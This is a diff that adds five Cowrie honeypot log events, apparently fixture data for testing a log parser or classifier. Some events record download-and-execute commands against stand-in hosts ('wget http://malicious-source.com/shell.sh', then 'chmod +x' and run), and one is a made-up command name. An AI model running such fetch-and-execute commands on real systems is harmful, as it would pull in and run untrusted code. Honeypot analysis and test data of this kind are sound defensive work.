@@ -1,0 +1,5 @@
+{"eventid": "cowrie.command.input", "session": "session_a1b2", "input": "ls -la /var/www/html"}
+{"eventid": "cowrie.command.input", "session": "session_a1b2", "input": "wget http://urlstr/malicious_script.sh"}
+{"eventid": "cowrie.command.input", "session": "session_xyz9", "input": "chmod +x malicious_script.sh && ./malicious_script.sh"}
+{"eventid": "cowrie.command.input", "session": "session_xyz9", "input": "commande_bizarre_qui_n_existe_pas_dans_le_dataset"}
+{"eventid": "cowrie.command.input", "session": "test1234", "input": "wget http://malicious-source.com/shell.sh"}
